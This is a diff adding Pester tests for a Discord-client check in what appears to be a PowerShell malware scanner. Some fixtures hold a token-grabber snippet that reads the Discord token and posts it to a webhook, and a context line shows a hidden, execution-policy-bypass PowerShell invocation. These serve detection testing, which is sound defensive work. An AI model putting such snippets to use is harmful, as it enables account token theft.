@@ -142,6 +142,119 @@ powershell -w h -nop -ep bypass
     }
 }
 
+Describe 'Discord client check' {
+
+    BeforeAll {
+        function New-DiscordFixtureRoot {
+            param(
+                [string]$Index = 'module.exports = require("./core.asar");',
+                [string]$ExtraName = '',
+                [string]$ExtraText = ''
+            )
+
+            $root   = Join-Path $TestDrive ('discord-' + [guid]::NewGuid().ToString('N'))
+            $folder = Join-Path $root 'app-1.0.0\modules\discord_desktop_core-1\discord_desktop_core'
+            New-Item -ItemType Directory -Path $folder -Force | Out-Null
+            Set-Content -LiteralPath (Join-Path $folder 'index.js') -Value $Index
+
+            if ($ExtraName) {
+                Set-Content -LiteralPath (Join-Path $folder $ExtraName) -Value $ExtraText
+            }
+
+            return $root
+        }
+    }
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'leaves a stock Discord client alone' {
+        $root = New-DiscordFixtureRoot
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'ignores a machine without Discord installed' {
+        Test-DiscordClient -Roots @((Join-Path $TestDrive 'no-discord-here'))
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'reports a modified loader for manual review' {
+        $root = New-DiscordFixtureRoot -Index 'console.log("hello");'
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-MODIFIED'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Removable | Should -BeFalse
+        Test-Path -LiteralPath $script:Findings[0].Target | Should -BeTrue
+    }
+
+    It 'raises a token-stealing loader to High' {
+        $index = @'
+const token = localStorage.getItem("token");
+fetch("https://discord.com/api/webhooks/1/abc", { method: "POST", body: token });
+'@
+        $root = New-DiscordFixtureRoot -Index $index
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-INJECTED'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Detail | Should -Match 'token'
+        $script:Findings[0].Detail | Should -Match 'webhook'
+    }
+
+    It 'recognises a known client mod as information' {
+        $index = 'module.exports = require("./core.asar"); require("C:\Users\Test\AppData\Roaming\BetterDiscord\data\betterdiscord.asar");'
+        $root  = New-DiscordFixtureRoot -Index $index
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-MOD'
+        $script:Findings[0].Severity | Should -Be 'Info'
+    }
+
+    It 'flags an extra token-stealing script in the client folder' {
+        $grabber = @'
+const token = localStorage.getItem("token");
+fetch("https://discord.com/api/webhooks/1/abc", { body: token });
+'@
+        $root = New-DiscordFixtureRoot -ExtraName 'grabber.js' -ExtraText $grabber
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-EXTRA'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Target | Should -Match 'grabber\.js$'
+    }
+
+    It 'reports a harmless extra script as Medium' {
+        $root = New-DiscordFixtureRoot -ExtraName 'helper.js' -ExtraText 'console.log("helper");'
+
+        Test-DiscordClient -Roots @($root)
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'DISCORD-EXTRA'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+    }
+}
+
 Describe 'Quarantine and restore' {
 
     BeforeEach {
